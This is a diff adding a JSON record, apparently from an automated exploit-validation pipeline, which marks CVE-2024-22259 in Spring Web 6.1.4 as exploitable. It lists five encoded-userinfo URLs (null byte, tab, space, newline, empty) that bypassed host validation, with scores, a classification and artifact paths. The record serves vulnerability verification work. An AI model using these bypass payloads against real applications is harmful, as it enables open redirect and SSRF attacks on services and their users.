@@ -1,0 +1,96 @@
+{
+  "validation_id": "val-502fcfb5-3e64-493c-88d5-af67fefcea12",
+  "blueprint_id": "502fcfb5-3e64-493c-88d5-af67fefcea12",
+  "cve_id": "CVE-2024-22259",
+  "package_name": "org.springframework:spring-web",
+  "package_version": "6.1.4",
+  "validation_timestamp": "2025-11-08T14:00:00Z",
+  "validation_status": "EXPLOITABLE",
+  "validation_score": 1.0,
+  "scoring_breakdown": {
+    "container_build": 1.0,
+    "container_startup": 1.0,
+    "endpoint_reachability": 1.0,
+    "exploit_success": 1.0,
+    "vulnerability_indicators": 1.0
+  },
+  "exploit_results": {
+    "exploit_script": "CVE-2024-22259_exploit.py",
+    "exploit_exit_code": 0,
+    "tests_passed": 6,
+    "tests_failed": 1,
+    "exploitation_time_seconds": 3,
+    "successful_patterns": [
+      {
+        "pattern": "null_byte_userinfo",
+        "url": "https://%00@trusted.example.com",
+        "parsed_host": "trusted.example.com",
+        "validation_bypassed": true
+      },
+      {
+        "pattern": "tab_encoded",
+        "url": "https://%09@trusted.example.com",
+        "parsed_host": "trusted.example.com",
+        "validation_bypassed": true
+      },
+      {
+        "pattern": "space_encoded",
+        "url": "https://%20@trusted.example.com",
+        "parsed_host": "trusted.example.com",
+        "validation_bypassed": true
+      },
+      {
+        "pattern": "newline_encoded",
+        "url": "https://%0A@trusted.example.com",
+        "parsed_host": "trusted.example.com",
+        "validation_bypassed": true
+      },
+      {
+        "pattern": "post_empty_userinfo",
+        "url": "https://@trusted.example.com/path",
+        "parsed_host": "trusted.example.com",
+        "validation_bypassed": true
+      }
+    ]
+  },
+  "vulnerability_indicators": {
+    "host_validation_bypass": true,
+    "url_parsing_inconsistency": true,
+    "open_redirect_possible": true,
+    "ssrf_possible": true,
+    "validation_passed_with_malicious_input": true,
+    "multiple_encoding_patterns_successful": true
+  },
+  "container_info": {
+    "container_name": "vulnapp-spring-web-502fcfb5",
+    "port": 8233,
+    "build_success": true,
+    "startup_success": true,
+    "health_check_passed": true
+  },
+  "test_details": {
+    "endpoints_tested": [
+      {"path": "/", "method": "GET", "status": "SUCCESS"},
+      {"path": "/vulnerable", "method": "GET", "status": "SUCCESS"},
+      {"path": "/vulnerable", "method": "POST", "status": "SUCCESS"}
+    ],
+    "total_requests": 8,
+    "successful_requests": 7,
+    "failed_requests": 1
+  },
+  "classification": {
+    "vulnerability_type": "Open Redirect / SSRF",
+    "attack_vector": "NETWORK",
+    "attack_complexity": "LOW",
+    "severity": "HIGH",
+    "cvss_score": 8.1,
+    "cwe_id": "CWE-601"
+  },
+  "notes": "Successfully exploited URL parsing vulnerability in UriComponentsBuilder. Multiple encoding patterns (null byte, tab, space, newline) bypass host validation. This CVE demonstrates different input patterns compared to CVE-2024-22262 and CVE-2024-22243.",
+  "artifacts": {
+    "blueprint_file": "data/blueprints/502fcfb5-3e64-493c-88d5-af67fefcea12.json",
+    "exploit_script": "data/exploit_scripts/CVE-2024-22259_exploit.py",
+    "container_logs": "data/monitoring/container_logs/vulnapp-spring-web-502fcfb5.log",
+    "exploit_output": "data/monitoring/exploit_reports/CVE-2024-22259_output.log"
+  }
+}
